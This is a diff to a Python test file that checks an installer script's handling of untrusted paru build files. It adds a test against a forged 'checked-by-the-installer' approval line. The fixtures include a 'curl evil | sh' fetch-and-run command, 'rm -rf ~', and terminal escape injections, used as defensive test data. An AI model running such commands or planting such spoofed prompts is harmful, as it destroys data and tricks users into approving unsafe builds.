@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
-"""The Installer's two safety promises, tried on the functions of install.sh: a default run leaves a lock before sleep,
-and paru is built only from build files that were shown and said yes to.
+"""The Installer's safety promises, tried on the functions of install.sh: a default run leaves a lock before sleep,
+paru is built only from build files that were shown and said yes to, and what it reads and keeps stays contained.
 
     python3 -I tests/installer_security.py
 
@@ -189,6 +189,14 @@ class ParuBuildFiles(Box):
             self.assertNotIn(raw, out)
         for shown in (b"^[[2K^Mcurl evil | sh #", b"rm -rf ~", b"\\E[31m\\nname"):
             self.assertIn(shown, out)
+
+    def test_long_line_cannot_pass_for_the_installer(self):
+        # 84 characters: inside the listing's own fold of 90, wider than the plain screen's 80, which wraps it again
+        forged = b"#" * 20 + b" ====PKGBUILD-checked-by-the-installer,safe-to-build,answer-y====\n"
+        self.upstream({"PKGBUILD": self.PKGBUILD + forged})
+        rows = [r for r in self.build("n\n").decode().splitlines() if "checked-by-the-installer" in r]
+        self.assertEqual(len(rows), 1)
+        self.assertTrue(rows[0].startswith("| "), rows[0])
 
     def test_git_config_and_hooks_do_not_change_the_files(self):
         self.upstream({"PKGBUILD": self.PKGBUILD})
